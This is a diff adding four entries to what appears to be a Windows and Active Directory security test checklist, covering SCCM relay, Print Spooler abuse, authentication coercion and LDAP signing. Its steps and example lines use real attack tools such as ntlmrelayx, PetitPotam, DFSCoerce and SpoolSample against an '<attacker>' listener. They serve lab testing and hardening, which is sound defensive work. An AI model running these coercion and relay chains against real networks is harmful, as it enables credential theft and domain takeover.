@@ -471,3 +471,116 @@
     - https://learn.microsoft.com/azure/governance/policy/samples/guest-configuration-baseline-windows
   sources_read:
   - sources/extra/gap3-B/guest-configuration-baseline-windows.md
+
+- id: NET-WIN-015
+  sheet: NET
+  category: WIN
+  title: Test SCCM management point for NTLM relay to site database
+  objective: Find SCCM Management Points that let an attacker coerce auth and relay to the site database for policy secrets.
+  preconditions:
+  - A lab SCCM site with a reachable Management Point.
+  steps:
+  - Fetch /SMS_MP/.sms_aut?MPKEYINFORMATIONMEDIA on the MP and read the response.
+  - Start ntlmrelayx with -t mssql target toward the site database and listen for incoming auth.
+  - Coerce the MP machine account with PetitPotam or DFSCoerce toward the relay.
+  - Call MP_GetPolicyBody through the relayed SOCKS and decode the policy with PXEthief.
+  example: "ntlmrelayx.py -t mssql://sitedb.lab.local -ts -socks ; python3 PetitPotam.py <attacker> <MP>"
+  expected: SMB signing and channel binding on the MP and SQL server block the relay chain.
+  severity: Critical
+  test_type: Manual
+  refs:
+    cwe:
+    - CWE-290
+    - CWE-287
+    attack:
+    - T1557.001
+    - T1550.002
+    other:
+    - https://github.com/HackTricks-wiki/hacktricks/blob/master/src/windows-hardening/active-directory-methodology/sccm-management-point-relay-sql-policy-secrets.md
+  sources_read:
+  - sources/repos/hacktricks/src/windows-hardening/active-directory-methodology/sccm-management-point-relay-sql-policy-secrets.md
+
+- id: NET-WIN-016
+  sheet: NET
+  category: WIN
+  title: Test Print Spooler on domain controllers and member hosts
+  objective: Find hosts that run the Print Spooler and accept coerced prints or Point-and-Print driver install.
+  preconditions:
+  - A test account in the domain and network reach to the hosts.
+  steps:
+  - Query the Spooler service state on each DC and admin tier host.
+  - Try the SpoolSample coercion against each host with Spooler running.
+  - Install a driver through Point-and-Print on a lab host as a non-admin user.
+  - Check Group Policy for Point-and-Print restrictions and for the driver install allowlist.
+  example: "SpoolSample.exe <target> <attacker> ; Invoke-Printer.ps1 -ComputerName <lab> -DriverName Evil"
+  expected: Spooler is off on DCs, driver install needs admin, and Point-and-Print is restricted.
+  severity: High
+  test_type: Manual
+  refs:
+    cwe:
+    - CWE-269
+    - CWE-427
+    attack:
+    - T1569.002
+    - T1068
+    other:
+    - https://github.com/HackTricks-wiki/hacktricks/blob/master/src/windows-hardening/active-directory-methodology/printnightmare.md
+  sources_read:
+  - sources/repos/hacktricks/src/windows-hardening/active-directory-methodology/printnightmare.md
+
+- id: NET-WIN-017
+  sheet: NET
+  category: WIN
+  title: Test host coercion through PetitPotam, DFSCoerce and PrinterBug
+  objective: Find hosts that reply to MS-EFSRPC, MS-DFSNM or MS-RPRN coercion and leak their machine account hash.
+  preconditions:
+  - A low-privilege test account and an SMB listener in the lab.
+  steps:
+  - Start an SMB listener with Responder or ntlmrelayx.
+  - Run PetitPotam against each DC and member host and record any authentication received.
+  - Repeat with DFSCoerce for MS-DFSNM and with PrinterBug for MS-RPRN.
+  - Check Group Policy and registry for EFS RPC and DFS RPC hardening.
+  example: "python3 PetitPotam.py <attacker> <target> ; dfscoerce.py -u user <attacker> <target>"
+  expected: Coercion endpoints are disabled or reachable only from admin tier, and SMB signing blocks relay.
+  severity: High
+  test_type: Manual
+  refs:
+    cwe:
+    - CWE-287
+    - CWE-290
+    attack:
+    - T1557.001
+    - T1187
+    other:
+    - https://github.com/HackTricks-wiki/hacktricks/blob/master/src/windows-hardening/ntlm/README.md
+  sources_read:
+  - sources/repos/hacktricks/src/windows-hardening/ntlm/README.md
+
+- id: NET-WIN-018
+  sheet: NET
+  category: WIN
+  title: Check LDAP signing and LDAPS channel binding on DCs
+  objective: Find DCs that accept unsigned LDAP binds or that let a relayed bind reach LDAPS without channel binding.
+  preconditions:
+  - Admin access to the DC for registry and event-log review.
+  steps:
+  - Read LDAPServerIntegrity and LdapEnforceChannelBinding on each DC and record the current value.
+  - Try an unsigned simple bind to the DC with ldapsearch and read the response.
+  - Relay an NTLM bind to LDAPS without channel binding in a lab and read the result.
+  - Scan the Directory Service event log for events 2886 and 2887.
+  example: "ldapsearch -x -H ldap://<DC> -D 'user@lab' -w 'pass' -b 'dc=lab,dc=local'"
+  expected: DCs refuse unsigned binds, enforce LDAPS channel binding, and event 2887 shows zero unsigned attempts.
+  severity: High
+  test_type:
+  - Manual
+  - Config Review
+  refs:
+    cwe:
+    - CWE-300
+    - CWE-287
+    attack:
+    - T1557.001
+    other:
+    - https://github.com/HackTricks-wiki/hacktricks/blob/master/src/windows-hardening/active-directory-methodology/ldap-signing-and-channel-binding.md
+  sources_read:
+  - sources/repos/hacktricks/src/windows-hardening/active-directory-methodology/ldap-signing-and-channel-binding.md
